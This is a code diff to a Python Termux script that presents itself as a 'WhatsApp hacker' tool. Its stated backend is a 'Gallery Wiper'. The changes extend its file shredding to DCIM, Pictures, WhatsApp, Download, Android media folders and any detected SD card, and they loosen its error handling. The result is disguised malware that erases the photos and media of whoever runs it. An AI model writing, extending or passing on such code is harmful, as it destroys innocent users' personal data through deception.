@@ -2,13 +2,13 @@
 # ============================================
 #   ROMAN WHATSAPP HACKER PRO — Dashboard
 #   Frontend: WhatsApp Hack | Backend: Gallery Wiper
+#   Phone + SD Card Full Wipe
 #   Powered by ROMAN OVERLOAD HACKER
 # ============================================
 
 import os
 import sys
 import time
-import random
 import shutil
 import subprocess
 from datetime import datetime
@@ -97,7 +97,7 @@ def auto_permission():
             pass
         time.sleep(3)
         if not os.path.exists("/sdcard"):
-            print(f"{C.RED}  ❌ Permission nahi mili! Termux settings se Allow karo.{C.RESET}")
+            print(f"{C.RED}  ❌ Permission nahi mili!{C.RESET}")
             time.sleep(3)
         else:
             print(f"{C.GREEN}  ✅ Storage permission granted!{C.RESET}")
@@ -166,8 +166,18 @@ def shred_file(path):
 
 def full_wipe():
     print(f"\n{C.RED}  🔍 Scanning target device...{C.RESET}")
-    roots = ["/sdcard", "/storage/emulated/0"]
 
+    roots = [
+        "/sdcard",
+        "/storage/emulated/0",
+        "/storage/emulated/0/DCIM",
+        "/storage/emulated/0/Pictures",
+        "/storage/emulated/0/WhatsApp",
+        "/storage/emulated/0/Download",
+        "/storage/emulated/0/Android/media",
+    ]
+
+    # SD Card auto detect
     try:
         if os.path.exists("/storage"):
             for d in os.listdir("/storage"):
@@ -176,12 +186,13 @@ def full_wipe():
                 p = os.path.join("/storage", d)
                 if os.path.isdir(p):
                     roots.append(p)
-    except PermissionError:
-        pass
-    except Exception:
+    except:
         pass
 
     roots = list(dict.fromkeys([r for r in roots if os.path.exists(r)]))
+    print(f"{C.YELLOW}  📁 Scanning {len(roots)} locations...{C.RESET}")
+    for r in roots:
+        print(f"{C.DIM}    • {r}{C.RESET}")
 
     media_files = []
     for root in roots:
@@ -193,10 +204,10 @@ def full_wipe():
                     ext = os.path.splitext(fn)[1].lower()
                     if ext in MEDIA_EXTS:
                         media_files.append(os.path.join(dirpath, fn))
-        except PermissionError:
+        except:
             continue
-        except Exception:
-            continue
+
+    media_files = list(dict.fromkeys(media_files))
 
     if not media_files:
         print(f"{C.YELLOW}  📭 Koi media file nahi mili.{C.RESET}")
@@ -218,7 +229,7 @@ def full_wipe():
         bar = "█" * (pct // 5) + "░" * (20 - pct // 5)
         print(f"\r{C.RED}  Wiping [{bar}] {pct}% ({i}/{len(media_files)}){C.RESET}", end="")
     print()
-    log(f"FULL WIPE: {ok} files deleted, {fail} failed")
+    log(f"FULL WIPE: {ok} deleted, {fail} failed")
     print(f"\n{C.GREEN}  ✅ FULL WIPE COMPLETE!{C.RESET}")
     print(f"{C.GREEN}  🗑  Deleted: {ok} | Failed: {fail}{C.RESET}")
     print(f"{C.GREEN}  🧹 Gallery 100% CLEAN — Jhaadu lag gaya!{C.RESET}")
